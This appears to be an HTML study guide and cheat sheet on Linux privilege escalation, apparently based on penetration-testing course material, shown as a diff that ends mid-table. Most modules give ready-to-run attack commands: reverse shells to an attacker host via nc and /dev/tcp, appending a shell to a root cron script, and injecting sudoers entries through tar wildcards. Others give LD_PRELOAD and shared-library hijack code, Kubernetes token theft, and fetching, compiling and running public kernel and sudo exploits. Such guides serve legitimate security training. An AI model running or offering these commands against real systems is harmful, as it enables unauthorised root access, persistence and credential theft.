@@ -1,0 +1,358 @@
+<!DOCTYPE html><html><head><meta charset='UTF-8'><meta name='viewport' content='width=device-width,initial-scale=1'><title>Linux Privilege Escalation</title><style>
+:root{--bg:#0a0e14;--panel:#111722;--panel2:#141b26;--border:#22303f;--green:#9fef00;--green-dim:#5c7a17;--white:#e6edf3;--grey:#8b95a1;--red:#ff5c5c;--orange:#ffb454;--blue:#58a6ff;}
+*{box-sizing:border-box;}body{background:var(--bg);color:var(--white);margin:0;padding:0;font-family:'Segoe UI',Arial,sans-serif;line-height:1.65;}
+.page{max-width:960px;margin:0 auto;padding:40px 28px 80px;}
+h1,h2,h3{font-family:'Consolas','Menlo',monospace;color:var(--white);}
+code{font-family:'Consolas','Menlo',monospace;background:#1a2230;color:var(--green);padding:1px 5px;border-radius:3px;font-size:.91em;}
+.cover{text-align:center;padding:80px 20px 50px;border-bottom:2px solid var(--green);margin-bottom:10px;}
+.cover-badge{display:inline-block;color:var(--bg);background:var(--green);font-family:'Consolas',monospace;font-weight:bold;padding:6px 16px;border-radius:3px;letter-spacing:2px;font-size:13px;}
+.cover-title{font-size:32px;margin:22px 0 12px;}.cover-sub{color:var(--grey);font-size:15px;margin-bottom:30px;}
+.cover-meta div{border-left:3px solid var(--green-dim);padding:5px 13px;font-size:13.5px;max-width:620px;margin:10px auto;}
+.toc{padding:28px 0 8px;}.toc h2{color:var(--green);font-size:13px;letter-spacing:3px;text-transform:uppercase;border-bottom:1px solid var(--border);padding-bottom:9px;}
+.toc-grid{display:grid;grid-template-columns:1fr 1fr;gap:8px;margin-top:13px;}
+.toc-item{display:flex;align-items:center;gap:10px;background:var(--panel);border:1px solid var(--border);border-radius:6px;padding:10px 13px;text-decoration:none;color:var(--white);font-size:13.5px;}
+.toc-num{color:var(--green);font-family:'Consolas',monospace;font-weight:bold;font-size:12px;}
+.module{padding:36px 0;border-top:1px solid var(--border);}
+.module h2{font-size:20px;display:flex;align-items:center;gap:12px;margin-bottom:14px;}
+.tag{background:var(--green);color:var(--bg);font-size:12px;padding:3px 9px;border-radius:4px;font-weight:bold;}
+.module h3{color:var(--green);font-size:15px;margin-top:22px;border-left:3px solid var(--green);padding-left:9px;}
+p{color:#c8d1dc;font-size:15px;}
+pre.code{background:#0d1117;border:1px solid var(--border);border-left:3px solid var(--green);border-radius:6px;padding:11px 14px;overflow-x:auto;white-space:pre-wrap;word-wrap:break-word;margin:9px 0;}
+pre.code code{background:none;padding:0;color:var(--white);font-size:13px;}
+pre.code .usr{color:var(--green);} pre.code .path{color:var(--blue);} pre.code .dollar{color:var(--grey);}
+.code-label{color:var(--blue);font-size:10px;letter-spacing:1px;text-transform:uppercase;margin:11px 0 -4px 0;font-family:'Consolas',monospace;}
+pre.output{background:#0a0e14;border:1px solid var(--border);border-radius:6px;padding:11px 14px;white-space:pre-wrap;word-wrap:break-word;margin:5px 0 12px;color:#9fb0c3;font-size:12.5px;}
+.opts{width:100%;border-collapse:collapse;margin:9px 0 15px;font-size:13px;}
+.opts th{text-align:left;color:var(--green);font-family:'Consolas',monospace;font-size:11px;text-transform:uppercase;border-bottom:1px solid var(--border);padding:7px 9px;}
+.opts td{padding:8px 9px;border-bottom:1px solid #1a2230;color:#c8d1dc;vertical-align:top;}
+.opts td.flag{font-family:'Consolas',monospace;color:var(--green);white-space:nowrap;font-weight:bold;}
+.cheat{width:100%;border-collapse:collapse;margin:12px 0;font-size:12px;}
+.cheat th{text-align:left;color:var(--green);font-family:'Consolas',monospace;font-size:11px;text-transform:uppercase;border-bottom:1px solid var(--border);padding:7px 9px;}
+.cheat td{padding:6px 9px;border-bottom:1px solid #1a2230;vertical-align:top;}
+.callout{display:flex;gap:10px;background:var(--panel2);border-radius:6px;padding:10px 14px;margin:12px 0;font-size:13.5px;color:#c8d1dc;border-left:3px solid var(--grey);}
+.callout.tip{border-left-color:var(--green);} .callout.warn{border-left-color:var(--orange);} .callout.note{border-left-color:var(--blue);}
+.diagram{margin:14px 0;border-radius:10px;overflow:hidden;box-shadow:0 0 0 1px var(--border);}
+.diagram svg{display:block;width:100%;height:auto;}
+footer{text-align:center;padding:28px 20px;color:var(--grey);font-size:12px;border-top:1px solid var(--border);font-family:'Consolas',monospace;}
+@media print{body{background:#0a0e14!important;-webkit-print-color-adjust:exact;print-color-adjust:exact;}}
+@media (max-width:700px){.toc-grid{grid-template-columns:1fr;}}
+</style>
+<body><div class='page'><section class="cover">
+<div class="cover-badge">LINUX &middot; PRIVESC</div>
+<h1 class="cover-title">LINUX PRIVILEGE ESCALATION</h1>
+<p class="cover-sub">Enumeration &middot; Misconfigurations &middot; Containers &middot; Kernel Exploits &middot; Hardening</p>
+<div class="cover-meta">
+<div><span>Focus</span>Every major path from a low-privileged Linux shell to root</div>
+</div></section><section class="toc"><h2>Contents</h2><div class="toc-grid"><a class="toc-item" href="#s01"><span class="toc-num">01</span><span>Enumeration Fundamentals</span></a><a class="toc-item" href="#s02"><span class="toc-num">02</span><span>Credential Hunting</span></a><a class="toc-item" href="#s03"><span class="toc-num">03</span><span>PATH Abuse</span></a><a class="toc-item" href="#s04"><span class="toc-num">04</span><span>Wildcard Abuse</span></a><a class="toc-item" href="#s05"><span class="toc-num">05</span><span>Escaping Restricted Shells</span></a><a class="toc-item" href="#s06"><span class="toc-num">06</span><span>Special Permissions (SUID/SGID)</span></a><a class="toc-item" href="#s07"><span class="toc-num">07</span><span>Sudo Rights Abuse</span></a><a class="toc-item" href="#s08"><span class="toc-num">08</span><span>Privileged Groups</span></a><a class="toc-item" href="#s09"><span class="toc-num">09</span><span>Capabilities</span></a><a class="toc-item" href="#s10"><span class="toc-num">10</span><span>Vulnerable Services</span></a><a class="toc-item" href="#s11"><span class="toc-num">11</span><span>Cron Job Abuse</span></a><a class="toc-item" href="#s12"><span class="toc-num">12</span><span>Containers (LXC/LXD)</span></a><a class="toc-item" href="#s13"><span class="toc-num">13</span><span>Docker</span></a><a class="toc-item" href="#s14"><span class="toc-num">14</span><span>Kubernetes</span></a><a class="toc-item" href="#s15"><span class="toc-num">15</span><span>Logrotate</span></a><a class="toc-item" href="#s16"><span class="toc-num">16</span><span>Miscellaneous Techniques</span></a><a class="toc-item" href="#s17"><span class="toc-num">17</span><span>Kernel Exploits</span></a><a class="toc-item" href="#s18"><span class="toc-num">18</span><span>Shared Libraries (LD_PRELOAD)</span></a><a class="toc-item" href="#s19"><span class="toc-num">19</span><span>Shared Object Hijacking</span></a><a class="toc-item" href="#s20"><span class="toc-num">20</span><span>Python Library Hijacking</span></a><a class="toc-item" href="#s21"><span class="toc-num">21</span><span>Sudo CVEs</span></a><a class="toc-item" href="#s22"><span class="toc-num">22</span><span>Polkit (Pwnkit)</span></a><a class="toc-item" href="#s23"><span class="toc-num">23</span><span>Dirty Pipe</span></a><a class="toc-item" href="#s24"><span class="toc-num">24</span><span>Netfilter</span></a><a class="toc-item" href="#s25"><span class="toc-num">25</span><span>Linux Hardening</span></a><a class="toc-item" href="#s26"><span class="toc-num">26</span><span>Cheat Sheet</span></a></div></section><section class="module" id="s01"><h2><span class="tag">01</span> Enumeration Fundamentals</h2>
+<p>Enumeration is the key to privilege escalation. Always orient yourself first: <code>whoami</code>, <code>id</code>, <code>hostname</code>, <code>ip a</code>, <code>sudo -l</code>.</p>
+<table class='opts'><thead><tr><th>Check</th><th>Command</th></tr></thead><tbody>
+<tr><td class='flag'>OS / version</td><td><code>cat /etc/os-release</code>, <code>cat /etc/lsb-release</code></td></tr>
+<tr><td class='flag'>Kernel version</td><td><code>uname -a</code> (public exploits may exist -- use caution on prod)</td></tr>
+<tr><td class='flag'>Users / groups</td><td><code>cat /etc/passwd</code>, <code>cat /etc/group</code>, <code>getent group sudo</code></td></tr>
+<tr><td class='flag'>Who's around</td><td><code>w</code>, <code>who</code>, <code>lastlog</code></td></tr>
+<tr><td class='flag'>Home directories</td><td><code>ls /home</code>; check <code>.bash_history</code>, <code>.ssh/</code>, config files per user</td></tr>
+<tr><td class='flag'>Sudo rights</td><td><code>sudo -l</code> -- NOPASSWD entries need no password at all</td></tr>
+<tr><td class='flag'>Cron jobs</td><td><code>ls -la /etc/cron.daily/</code>, <code>cat /etc/crontab</code></td></tr>
+<tr><td class='flag'>Writable dirs/files</td><td><code>find / -path /proc -prune -o -type d -perm -o+w 2&gt;/dev/null</code></td></tr>
+<tr><td class='flag'>SUID/SGID binaries</td><td><code>find / -user root -perm -4000 -exec ls -ldb {} \; 2&gt;/dev/null</code></td></tr>
+<tr><td class='flag'>Mounted/unmounted FS</td><td><code>lsblk</code>, <code>cat /etc/fstab</code>, <code>df -h</code></td></tr>
+<tr><td class='flag'>Network</td><td><code>ip a</code>, <code>cat /etc/hosts</code>, <code>arp -a</code>, <code>route</code></td></tr>
+<tr><td class='flag'>Installed packages</td><td><code>apt list --installed</code>, cross-reference against GTFOBins</td></tr>
+<tr><td class='flag'>History files</td><td><code>find / -type f \( -name *_hist -o -name *_history \) 2&gt;/dev/null</code></td></tr>
+<tr><td class='flag'>Running processes</td><td><code>ps aux | grep root</code>; watch live with <b>pspy</b> (no root needed)</td></tr>
+</tbody></table>
+<div class="code-label">Cross-reference installed binaries against GTFOBins in one line</div>
+<pre class="code"><code>for i in $(curl -s https://gtfobins.org/api.json | jq -r '.executables | keys[]'); do
+  if grep -q "$i" installed_pkgs.list; then echo "Check for GTFO: $i"; fi
+done</code></pre>
+<div class="callout tip"><span class="callout-icon">&#10022;</span><div>Run LinPEAS/LinEnum in a real engagement for coverage, but build your own manual methodology too -- tools fail, get flagged, or can't be uploaded, and understanding beats re-typing a cheat sheet.</div></div>
+</section><section class="module" id="s02"><h2><span class="tag">02</span> Credential Hunting</h2>
+<p>Credentials turn up in config files (.conf/.config/.xml), shell scripts, bash history, backups (.bak), databases, and the web root.</p>
+<div class="code-label">Classic win: WordPress DB creds</div>
+<pre class="code"><code>grep 'DB_USER\|DB_PASSWORD' wp-config.php</code></pre>
+<div class="code-label">Find every config-like file on the box</div>
+<pre class="code"><code>find / ! -path "*/proc/*" -iname "*config*" -type f 2>/dev/null</code></pre>
+<div class="code-label">SSH keys -- check known_hosts for lateral movement targets</div>
+<pre class="code"><code>ls ~/.ssh   # id_rsa, id_rsa.pub, known_hosts</code></pre>
+<div class="callout tip"><span class="callout-icon">&#10022;</span><div>Password reuse is common -- try every credential you find against every user and every exposed service (SSH, DB, other web apps) on the box.</div></div>
+</section><section class="module" id="s03"><h2><span class="tag">03</span> PATH Abuse</h2>
+<p>PATH is the ordered list of directories the shell searches for a command name. If you can write to a directory earlier in PATH than the real binary -- or prepend your own working directory -- you can shadow a common command.</p>
+<pre class="code"><code>echo $PATH
+PATH=.:${PATH}
+export PATH
+touch ls
+echo 'echo "PATH ABUSE!!"' > ls
+chmod +x ls
+ls          # runs YOUR ls instead of /bin/ls</code></pre>
+<div class="callout warn"><span class="callout-icon">&#9888;</span><div>This is exactly why sudoers entries and cron scripts should always call binaries by absolute path -- a bare command name trusts whatever PATH resolves to at run time.</div></div>
+</section><section class="module" id="s04"><h2><span class="tag">04</span> Wildcard Abuse</h2>
+<p>A wildcard (<code>*</code>) expanded by the shell inside a privileged script can be turned into extra command-line arguments -- classic with <code>tar</code>'s <code>--checkpoint-action</code>.</p>
+<div class="code-label">Vulnerable cron job (runs every minute, wildcard over the whole directory)</div>
+<pre class="code"><code>*/01 * * * * cd /home/htb-student && tar -zcf /home/htb-student/backup.tar.gz *</code></pre>
+<div class="code-label">Craft filenames that tar interprets as flags</div>
+<pre class="code"><code>echo 'echo "htb-student ALL=(root) NOPASSWD: ALL" >> /etc/sudoers' > root.sh
+echo "" > "--checkpoint-action=exec=sh root.sh"
+echo "" > --checkpoint=1
+# wait for the cron job to fire, then:
+sudo -l   # ALL=(root) NOPASSWD: ALL</code></pre>
+</section><section class="module" id="s05"><h2><span class="tag">05</span> Escaping Restricted Shells</h2>
+<p>rbash/rksh/rzsh limit directory changes, env var edits, and commands outside a set. Common breakout techniques:</p>
+<table class='opts'><thead><tr><th>Technique</th><th>Example</th></tr></thead><tbody>
+<tr><td class='flag'>Command injection</td><td><code>ls -l `pwd`</code> -- runs pwd via backtick substitution inside an allowed command</td></tr>
+<tr><td class='flag'>Command substitution</td><td>Execute an unrestricted command inside <code>` `</code> or <code>$()</code></td></tr>
+<tr><td class='flag'>Command chaining</td><td>Separate commands with <code>;</code> or <code>|</code> if the shell allows it</td></tr>
+<tr><td class='flag'>Env variable abuse</td><td>Modify a variable the shell uses to decide where/what to execute</td></tr>
+<tr><td class='flag'>Shell functions</td><td>Define a function that runs an otherwise-restricted command</td></tr>
+</tbody></table>
+</section><section class="module" id="s06"><h2><span class="tag">06</span> Special Permissions (SUID/SGID)</h2>
+<div class="code-label">Find SUID binaries owned by root</div>
+<pre class="code"><code>find / -user root -perm -4000 -exec ls -ldb {} \; 2>/dev/null</code></pre>
+<div class="code-label">Find SGID binaries</div>
+<pre class="code"><code>find / -user root -perm -6000 -exec ls -ldb {} \; 2>/dev/null</code></pre>
+<div class="callout tip"><span class="callout-icon">&#10022;</span><div><b>GTFOBins</b> catalogs how to abuse hundreds of common binaries (SUID, sudo, capabilities) to break out, read files, or get a shell. e.g. <code>sudo apt-get update -o APT::Update::Pre-Invoke::=/bin/sh</code> drops a root shell via apt's Pre-Invoke hook.</div></div>
+</section><section class="module" id="s07"><h2><span class="tag">07</span> Sudo Rights Abuse</h2>
+<pre class="code"><code>sudo -l   # NOPASSWD entries need no password at all</code></pre>
+<div class="code-label">Example: tcpdump's postrotate-command flag abused for a root reverse shell</div>
+<pre class="code"><code>echo 'rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc ATTACKER 443 >/tmp/f' > /tmp/.test
+sudo /usr/sbin/tcpdump -ln -i ens192 -w /dev/null -W 1 -G 1 -z /tmp/.test -Z root</code></pre>
+<div class="callout warn"><span class="callout-icon">&#9888;</span><div>Two best practices violated here: the sudoers entry should specify the absolute binary path (prevents PATH abuse) and should grant the narrowest possible command, not a flexible flag like <code>-z</code>.</div></div>
+</section><section class="module" id="s08"><h2><span class="tag">08</span> Privileged Groups</h2>
+<table class='opts'><thead><tr><th>Group</th><th>Abuse</th></tr></thead><tbody>
+<tr><td class='flag'>lxd / lxc</td><td>Build/import a privileged container, mount host <code>/</code> at <code>/mnt/root</code></td></tr>
+<tr><td class='flag'>docker</td><td><code>docker run -v /root:/mnt -it ubuntu</code> -- mounts host dir, equivalent to root</td></tr>
+<tr><td class='flag'>disk</td><td>Full access to <code>/dev/sda1</code> etc. -- use <code>debugfs</code> to read the whole filesystem as root</td></tr>
+<tr><td class='flag'>adm</td><td>Read all of <code>/var/log</code> -- not direct root, but can leak cron activity and secrets</td></tr>
+</tbody></table>
+<div class="code-label">LXD/LXC privileged-container escape</div>
+<pre class="code"><code>lxc image import alpine.tar.gz alpine.tar.gz.root --alias alpine
+lxc init alpine r00t -c security.privileged=true
+lxc config device add r00t mydev disk source=/ path=/mnt/root recursive=true
+lxc start r00t
+lxc exec r00t /bin/sh
+# cd /mnt/root/root -- full host filesystem as root</code></pre>
+</section><section class="module" id="s09"><h2><span class="tag">09</span> Capabilities</h2>
+<p>Capabilities split root's power into fine-grained chunks a binary can hold without full root.</p>
+<table class='opts'><thead><tr><th>Capability</th><th>Danger</th></tr></thead><tbody>
+<tr><td class='flag'>cap_setuid / cap_setgid</td><td>Change effective UID/GID -- direct path to root</td></tr>
+<tr><td class='flag'>cap_sys_admin</td><td>Broad admin actions, mount/unmount, system settings</td></tr>
+<tr><td class='flag'>cap_dac_override</td><td>Bypass file read/write/execute permission checks entirely</td></tr>
+</tbody></table>
+<div class="code-label">Enumerate every capability set on the box</div>
+<pre class="code"><code>find /usr/bin /usr/sbin /usr/local/bin /usr/local/sbin -type f -exec getcap {} \;</code></pre>
+<div class="code-label">Exploit cap_dac_override on vim to blank root's password hash</div>
+<pre class="code"><code>echo -e ':%s/^root:[^:]*:/root::/\nwq!' | /usr/bin/vim.basic -es /etc/passwd
+su   # no password prompt now</code></pre>
+</section><section class="module" id="s10"><h2><span class="tag">10</span> Vulnerable Services</h2>
+<p>Example: GNU Screen 4.5.0 -- missing permission check when opening a log file lets a SUID screen binary be used to overwrite <code>/etc/ld.so.preload</code>, loading an attacker-controlled shared library into every subsequent privileged process.</p>
+<pre class="code"><code>screen -v   # Screen version 4.05.00 (GNU)
+./screen_exploit.sh
+# id -> uid=0(root)</code></pre>
+<div class="callout tip"><span class="callout-icon">&#10022;</span><div>Check every installed service's version against known CVEs (Nagios, Exim, Samba, ProFTPd, etc.) -- this class of bug recurs constantly.</div></div>
+</section><section class="module" id="s11"><h2><span class="tag">11</span> Cron Job Abuse</h2>
+<p>Look for world-writable scripts run as root by cron, or misconfigured intervals (<code>*/3 * * * *</code> meant to be every 3 hours, actually every 3 minutes).</p>
+<div class="code-label">Find candidate scripts</div>
+<pre class="code"><code>find / -path /proc -prune -o -type f -perm -o+w 2>/dev/null</code></pre>
+<div class="code-label">pspy -- watch what cron actually runs, no root needed</div>
+<pre class="code"><code>./pspy64 -pf -i 1000</code></pre>
+<div class="code-label">Append a reverse shell to the end of a writable, root-run script</div>
+<pre class="code"><code>echo 'bash -i >& /dev/tcp/10.10.14.3/443 0>&1' >> /dmz-backups/backup.sh
+# keep the original script logic intact above this line, then wait for the next run</code></pre>
+</section><section class="module" id="s12"><h2><span class="tag">12</span> Containers (LXC/LXD)</h2>
+<p>LXC/LXD is operating-system-level virtualization sharing the host kernel. A member of the <code>lxd</code> group can escape to root even without an existing container, by importing an unprivileged community template and marking it privileged.</p>
+<pre class="code"><code>lxc image import ubuntu-template.tar.xz --alias ubuntutemp
+lxc init ubuntutemp privesc -c security.privileged=true
+lxc config device add privesc host-root disk source=/ path=/mnt/root recursive=true
+lxc start privesc
+lxc exec privesc /bin/bash
+ls -l /mnt/root   # full host filesystem, root-owned</code></pre>
+</section><section class="module" id="s13"><h2><span class="tag">13</span> Docker</h2>
+<table class='opts'><thead><tr><th>Scenario</th><th>Escape</th></tr></thead><tbody>
+<tr><td class='flag'>In the docker group</td><td><code>docker run -v /:/mnt --rm -it ubuntu chroot /mnt bash</code></td></tr>
+<tr><td class='flag'>Writable docker.sock (even without group membership)</td><td><code>docker -H unix:///var/run/docker.sock run -v /:/mnt --rm -it ubuntu chroot /mnt bash</code></td></tr>
+<tr><td class='flag'>Inside a container with a shared/mounted host dir</td><td>Read SSH keys or other files directly from the mount, e.g. <code>cat /hostsystem/root/.ssh/id_rsa</code></td></tr>
+<tr><td class='flag'>docker.sock reachable but no local docker binary</td><td>Upload a static <code>docker</code> client, then <code>/tmp/docker -H unix:///app/docker.sock run --privileged -v /:/hostsystem &lt;image&gt;</code></td></tr>
+</tbody></table>
+<div class="callout warn"><span class="callout-icon">&#9888;</span><div>Mounting host <code>/</code> into any container -- privileged or not, your own container or someone else's via the socket -- is equivalent to full root on the host.</div></div>
+</section><section class="module" id="s14"><h2><span class="tag">14</span> Kubernetes</h2>
+<p>Key ports: API server 6443, Kubelet API 10250, read-only Kubelet 10255, etcd 2379/2380. Kubelet allows anonymous access by default.</p>
+<div class="code-label">List pods via the unauthenticated Kubelet API</div>
+<pre class="code"><code>curl https://10.129.10.11:10250/pods -k | jq .
+kubeletctl -i --server 10.129.10.11 pods
+kubeletctl -i --server 10.129.10.11 scan rce
+kubeletctl -i --server 10.129.10.11 exec "id" -p nginx -c nginx</code></pre>
+<div class="code-label">Extract the pod's service account token + CA cert, then check your rights</div>
+<pre class="code"><code>kubeletctl -i --server 10.129.10.11 exec "cat /var/run/secrets/kubernetes.io/serviceaccount/token" -p nginx -c nginx | tee k8.token
+kubeletctl --server 10.129.10.11 exec "cat /var/run/secrets/kubernetes.io/serviceaccount/ca.crt" -p nginx -c nginx | tee ca.crt
+kubectl --token=$(cat k8.token) --certificate-authority=ca.crt --server=https://10.129.10.11:6443 auth can-i --list</code></pre>
+<div class="code-label">If you can create pods: mount the host root filesystem into a new pod</div>
+<pre class="code"><code>apiVersion: v1
+kind: Pod
+metadata: {name: privesc, namespace: default}
+spec:
+  containers:
+  - name: privesc
+    image: nginx:1.14.2
+    volumeMounts: [{mountPath: /root, name: mount-root-into-mnt}]
+  volumes:
+  - name: mount-root-into-mnt
+    hostPath: {path: /}</code></pre>
+<pre class="code"><code>kubectl --token=$token --certificate-authority=ca.crt --server=https://TARGET:6443 apply -f privesc.yaml
+kubeletctl --server TARGET exec "cat /root/root/.ssh/id_rsa" -p privesc -c privesc</code></pre>
+</section><section class="module" id="s15"><h2><span class="tag">15</span> Logrotate</h2>
+<p>Requirements: write access to a log file, and logrotate running as a privileged user. Vulnerable versions: 3.8.6, 3.11.0, 3.15.0, 3.18.0 (via the <b>logrotten</b> exploit).</p>
+<pre class="code"><code>grep "create\|compress" /etc/logrotate.conf | grep -v "#"   # check which option is used
+git clone https://github.com/whotwagner/logrotten.git && cd logrotten
+gcc logrotten.c -o logrotten
+echo 'bash -i >& /dev/tcp/10.10.14.2/9001 0>&1' > payload
+nc -nlvp 9001 &
+./logrotten -p ./payload /tmp/tmp.log</code></pre>
+</section><section class="module" id="s16"><h2><span class="tag">16</span> Miscellaneous Techniques</h2>
+<h3>Passive traffic capture</h3>
+<p>If <code>tcpdump</code> is usable by an unprivileged user, tools like <b>net-creds</b> or <b>PCredz</b> can pull cleartext creds, Net-NTLMv2/SMBv2/Kerberos hashes off the wire for offline cracking.</p>
+<h3>NFS with no_root_squash</h3>
+<pre class="code"><code>showmount -e TARGET
+cat /etc/exports   # look for no_root_squash
+# on attacker box, as root:
+gcc shell.c -o shell   # setuid(0); setgid(0); system("/bin/bash");
+sudo mount -t nfs TARGET:/tmp /mnt
+cp shell /mnt && chmod u+s /mnt/shell
+# on target, as low-priv user:
+/tmp/shell   # instant root</code></pre>
+<h3>Hijacking tmux sessions</h3>
+<pre class="code"><code>ps aux | grep tmux        # find a root-owned shared socket
+ls -la /shareds            # confirm group-writable
+id                          # confirm membership in that group
+tmux -S /shareds            # attach -- inherits root's session</code></pre>
+</section><section class="module" id="s17"><h2><span class="tag">17</span> Kernel Exploits</h2>
+<p>Kernel exploits target the running kernel version directly (e.g. Dirty COW, CVE-2016-5195). Can cause instability or crashes -- use extreme caution on production systems.</p>
+<pre class="code"><code>uname -a
+cat /etc/lsb-release
+# google "linux <kernel version> exploit"
+gcc kernel_exploit.c -o kernel_exploit && chmod +x kernel_exploit
+./kernel_exploit   # drops to a root shell</code></pre>
+</section><section class="module" id="s18"><h2><span class="tag">18</span> Shared Libraries (LD_PRELOAD)</h2>
+<p>If a sudoers entry keeps the <code>LD_PRELOAD</code> environment variable (<code>env_keep+=LD_PRELOAD</code>), you can force any sudo-permitted command to load your own shared library first.</p>
+<pre class="code"><code>cat << 'EOF' > root.c
+#include <stdio.h>
+#include <sys/types.h>
+#include <stdlib.h>
+#include <unistd.h>
+void _init() {
+  unsetenv("LD_PRELOAD");
+  setgid(0); setuid(0);
+  system("/bin/bash");
+}
+EOF
+gcc -fPIC -shared -o root.so root.c -nostartfiles
+sudo LD_PRELOAD=/tmp/root.so /usr/sbin/apache2 restart</code></pre>
+</section><section class="module" id="s19"><h2><span class="tag">19</span> Shared Object Hijacking</h2>
+<p>A SUID binary with a custom RUNPATH pointing to a world-writable directory will load a malicious <code>.so</code> from there instead of the real library.</p>
+<pre class="code"><code>ldd payroll                       # libshared.so => /development/libshared.so
+readelf -d payroll | grep PATH    # RUNPATH: [/development]  (world-writable!)
+ls -la /development/              # confirm writable
+./payroll                         # errors: undefined symbol: dbquery</code></pre>
+<div class="code-label">Write a malicious library implementing the missing symbol</div>
+<pre class="code"><code>cat << 'EOF' > src.c
+#include<stdio.h>
+#include<stdlib.h>
+#include<unistd.h>
+void dbquery() {
+  printf("Malicious library loaded\n");
+  setuid(0);
+  system("/bin/sh -p");
+}
+EOF
+gcc src.c -fPIC -shared -o /development/libshared.so
+./payroll   # root shell</code></pre>
+</section><section class="module" id="s20"><h2><span class="tag">20</span> Python Library Hijacking</h2>
+<p>Three attack vectors when a sudo-runnable Python script imports a module:</p>
+<table class='opts'><thead><tr><th>Vector</th><th>Requirement</th></tr></thead><tbody>
+<tr><td class='flag'>Insecure write perms</td><td>The imported module's .py file itself is world/group-writable -- edit it directly</td></tr>
+<tr><td class='flag'>Library search path</td><td>A directory earlier in <code>sys.path</code> than the real module location is writable -- plant a same-named module there</td></tr>
+<tr><td class='flag'>PYTHONPATH env var</td><td>sudoers has <code>SETENV</code> for the python binary -- set PYTHONPATH to your own directory</td></tr>
+</tbody></table>
+<div class="code-label">Vector 1 -- edit the writable module directly (inject into the function actually called)</div>
+<pre class="code"><code>grep -r "def virtual_memory" /usr/local/lib/python3.8/dist-packages/psutil/*
+ls -l /usr/local/lib/python3.8/dist-packages/psutil/__init__.py   # -rw-r--rw-
+# insert: import os; os.system('id')   at the top of virtual_memory()
+sudo /usr/bin/python3 ./mem_status.py</code></pre>
+<div class="code-label">Vector 3 -- PYTHONPATH hijack (no file edit needed, no write access required beyond /tmp)</div>
+<pre class="code"><code>cat << 'EOF' > /tmp/psutil.py
+import os
+def virtual_memory():
+    os.system('id')
+EOF
+sudo PYTHONPATH=/tmp/ /usr/bin/python3 ./mem_status.py</code></pre>
+</section><section class="module" id="s21"><h2><span class="tag">21</span> Sudo CVEs</h2>
+<table class='opts'><thead><tr><th>CVE</th><th>Issue</th></tr></thead><tbody>
+<tr><td class='flag'>CVE-2021-3156 (Baron Samedit)</td><td>Heap overflow, sudo &lt;1.9.5p2 -- affects 1.8.31 (Ubuntu 20.04), 1.8.27 (Debian 10), 1.9.2 (Fedora 33)</td></tr>
+<tr><td class='flag'>CVE-2019-14287</td><td>sudo &lt;1.8.28 -- <code>sudo -u#-1</code> resolves to UID 0 even with a specific-user-only sudoers entry</td></tr>
+</tbody></table>
+<pre class="code"><code>sudo -V | head -n1
+git clone https://github.com/blasty/CVE-2021-3156.git && cd CVE-2021-3156 && make
+./sudo-hax-me-a-sandwich 1   # pick the matching target index</code></pre>
+<pre class="code"><code># CVE-2019-14287 (sudoers: ALL=(ALL) /usr/bin/id)
+sudo -u#-1 id   # uid=0(root)</code></pre>
+</section><section class="module" id="s22"><h2><span class="tag">22</span> Polkit (Pwnkit)</h2>
+<p>Polkit mediates privileged operations; <code>pkexec</code> runs a command as another user/root like sudo. CVE-2021-4034 (Pwnkit) is a memory-corruption bug in pkexec hidden for 10+ years.</p>
+<pre class="code"><code>pkexec -u root id   # normal, legitimate use
+git clone https://github.com/arthepsy/CVE-2021-4034.git && cd CVE-2021-4034
+gcc cve-2021-4034-poc.c -o poc
+./poc   # drops to root</code></pre>
+</section><section class="module" id="s23"><h2><span class="tag">23</span> Dirty Pipe</h2>
+<p>CVE-2022-0847 -- kernels 5.8 to 5.17. Lets a user with only read access to a file overwrite its contents via a pipe primitive (similar lineage to Dirty COW). Also affects Android.</p>
+<pre class="code"><code>uname -r
+git clone https://github.com/AlexisAhmed/CVE-2022-0847-DirtyPipe-Exploits.git
+cd CVE-2022-0847-DirtyPipe-Exploits && bash compile.sh
+./exploit-1          # blanks root's password in /etc/passwd, drops a root shell
+find / -perm -4000 2>/dev/null
+./exploit-2 /usr/bin/sudo   # or: hijack any found SUID binary for a root shell</code></pre>
+</section><section class="module" id="s24"><h2><span class="tag">24</span> Netfilter</h2>
+<p>Netfilter handles packet filtering/NAT/connection tracking in the kernel. Several memory-corruption CVEs here escalate to root.</p>
+<table class='opts'><thead><tr><th>CVE</th><th>Affected kernels</th></tr></thead><tbody>
+<tr><td class='flag'>CVE-2021-22555</td><td>2.6 - 5.11</td></tr>
+<tr><td class='flag'>CVE-2022-25636</td><td>5.4 - 5.6.10 (nf_dup_netdev.c heap OOB write)</td></tr>
+<tr><td class='flag'>CVE-2023-32233</td><td>up to 6.3.1 (nf_tables anonymous-set Use-After-Free)</td></tr>
+</tbody></table>
+<pre class="code"><code>uname -r
+wget https://raw.githubusercontent.com/google/security-research/master/pocs/linux/cve-2021-22555/exploit.c
+gcc -m32 -static exploit.c -o exploit && ./exploit</code></pre>
+<div class="callout warn"><span class="callout-icon">&#9888;</span><div>These kernel-level exploits can be unstable and crash the box -- confirm scope/impact tolerance before running on anything production.</div></div>
+</section><section class="module" id="s25"><h2><span class="tag">25</span> Linux Hardening</h2>
+<table class='opts'><thead><tr><th>Area</th><th>Control</th></tr></thead><tbody>
+<tr><td class='flag'>Patching</td><td>unattended-upgrades (Ubuntu/Debian) / yum-cron (RHEL); remove low-hanging kernel/service CVEs</td></tr>
+<tr><td class='flag'>Config management</td><td>Audit writable files/dirs and SUID binaries; absolute paths in cron/sudoers; no cleartext creds</td></tr>
+<tr><td class='flag'>User management</td><td>Least privilege for sudo/groups; log logon attempts; strong passphrase policy; reuse prevention via PAM + opasswd</td></tr>
+<tr><td class='flag'>Mandatory access control</td><td>SELinux / AppArmor to contain a compromised process</td></tr>
+<tr><td class='flag'>Auditing</td><td><b>Lynis</b> (<code>./lynis audit system</code>) for a hardening baseline; supplement, never replace, manual testing</td></tr>
+</tbody></table>
+</section><section class="module" id="s26"><h2><span class="tag">26</span> Cheat Sheet</h2>
+<table class='cheat'><thead><tr><th>Technique</th><th>Command / Payload</th></tr></thead><tbody>
+<tr><td>Orient yourself</td><td><code>whoami; id; hostname; ip a; sudo -l</code></td></tr>
+<tr><td>Writable dirs</td><td><code>find / -path /proc -prune -o -type d -perm -o+w 2&gt;/dev/null</code></td></tr>
+<tr><td>SUID binaries</td><td><code>find / -user root -perm -4000 -exec ls -ldb {} \; 2&gt;/dev/null</code></td></tr>
